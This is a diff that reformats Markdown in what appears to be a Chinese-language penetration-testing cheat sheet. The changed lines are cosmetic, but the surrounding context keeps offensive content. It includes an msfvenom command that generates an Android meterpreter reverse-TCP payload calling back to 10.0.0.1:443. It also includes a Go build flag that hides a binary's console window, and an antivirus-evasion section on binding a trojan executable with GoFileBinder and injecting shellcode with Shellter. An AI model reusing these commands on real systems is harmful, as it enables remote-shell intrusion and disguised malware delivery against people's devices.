@@ -70,8 +70,9 @@ msfvenom -p android/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=443 R > ./hack.
 ```
 
 **msfvenom 参数详解：**
+
 | 参数 | 说明 |
-|------|------|
+| ------|------|
 | `-a` | 指定系统位数（x86/x64） |
 | `--platform` | 指定操作系统 |
 | `-p` | 指定 payload |
@@ -305,10 +306,10 @@ hijackHTTPRequest = func(isHttps, url, req, forward, drop) {
 ### 主域名收集
 
 | 工具 | URL |
-|------|-----|
-| 站长之家备案查询 | https://icp.chinaz.com/ |
-| 站长之家 whois | https://whois.chinaz.com/ |
-| 同注册者域名查询 | https://website.informer.com/ |
+| ------|-----|
+| 站长之家备案查询 | <https://icp.chinaz.com/> |
+| 站长之家 whois | <https://whois.chinaz.com/> |
+| 同注册者域名查询 | <https://website.informer.com/> |
 
 ### 子域名收集
 
@@ -565,6 +566,7 @@ networks:
 ### 容器安全
 
 **容器漏洞：**
+
 - 硬编码凭据（数据库密码等）
 - 不同 Docker 版本的逃逸漏洞
 
@@ -766,7 +768,7 @@ go build -ldflags "-H windowsgui -w -s" main.go
 
 ### Shellcode 免杀
 
-- http://bypass.tidesec.com/ — 在线 Shellcode 免杀
+- <http://bypass.tidesec.com/> — 在线 Shellcode 免杀
 - GoFileBinder：打包捆绑 `GoFileBinder.exe 木马.exe xxx.txt`
 - Shellter：动态注入 `shellter`
 
